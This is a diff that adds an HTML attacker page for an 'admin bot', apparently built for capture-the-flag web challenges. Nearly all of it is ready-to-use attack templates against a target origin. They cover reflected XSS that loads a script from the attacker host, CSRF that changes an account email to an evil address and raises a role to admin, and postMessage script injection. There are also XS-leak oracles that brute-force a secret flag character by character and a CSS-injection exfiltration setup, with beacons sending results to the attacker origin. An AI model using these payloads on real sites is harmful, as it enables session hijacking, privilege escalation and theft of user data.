@@ -1,0 +1,55 @@
+<!doctype html>
+<!-- Page you hand to the admin bot: http(s)://ATT/www/bot.html
+     Uncomment ONE block. TARGET = the origin the bot is logged into (often http://localhost:PORT
+     or the docker service name from bot.js, NOT the public hostname). -->
+<meta charset="utf-8">
+<body>
+<script>
+const ATT = location.origin;
+const TARGET = 'http://localhost:1337';
+const log = (t, d = '') => navigator.sendBeacon(`${ATT}/log?t=${encodeURIComponent(t)}`, String(d));
+log('bot-loaded', navigator.userAgent);
+
+/* 1) Reflected XSS: just navigate the bot there
+location = TARGET + '/search?q=' + encodeURIComponent(`<script src=${ATT}/www/xss.js><\/script>`);
+*/
+
+/* 2) CSRF, form POST (works when the cookie is SameSite=None, or Lax + top-level GET, or same-site)
+const f = document.createElement('form');
+f.method = 'POST'; f.action = TARGET + '/api/change-email';
+for (const [k, v] of Object.entries({ email: 'me@evil.tld' })) {
+  const i = document.createElement('input'); i.name = k; i.value = v; f.appendChild(i);
+}
+document.body.appendChild(f); f.submit();
+*/
+
+/* 3) CSRF with a JSON body and no preflight (text/plain trick)
+const f = document.createElement('form');
+f.method = 'POST'; f.action = TARGET + '/api/role'; f.enctype = 'text/plain';
+const i = document.createElement('input'); i.name = '{"role":"admin","x":"'; i.value = '"}'; f.appendChild(i);
+document.body.appendChild(f); f.submit();
+*/
+
+/* 4) postMessage to a vulnerable listener
+const w = window.open(TARGET + '/app');
+setTimeout(() => w.postMessage({ type: 'render', html: `<img src=x onerror="import('${ATT}/www/xss.js')">` }, '*'), 1500);
+*/
+
+/* 5) XS-leak, frame counting: how many iframes does the result page have?
+const w = window.open(TARGET + '/search?q=CTF{a');
+setTimeout(() => { log('frames', w.length); w.close(); }, 1500);
+*/
+
+/* 6) XS-leak, error events: does this URL load (2xx) or fail (4xx/5xx)?
+const probe = (url) => new Promise(r => { const s = document.createElement('script');
+  s.src = url; s.onload = () => r(true); s.onerror = () => r(false); document.head.appendChild(s); });
+(async () => { for (const c of 'abcdefghijklmnopqrstuvwxyz0123456789_}') {
+  if (await probe(TARGET + '/search?q=CTF{' + c)) log('hit', c); } log('done'); })();
+*/
+
+/* 7) Keep the bot here while a slow exfil runs (CSS injection, @import chain)
+const fr = document.createElement('iframe'); fr.src = TARGET + '/page?css=...'; fr.width = 1000; fr.height = 800;
+document.body.appendChild(fr);
+*/
+</script>
+</body>
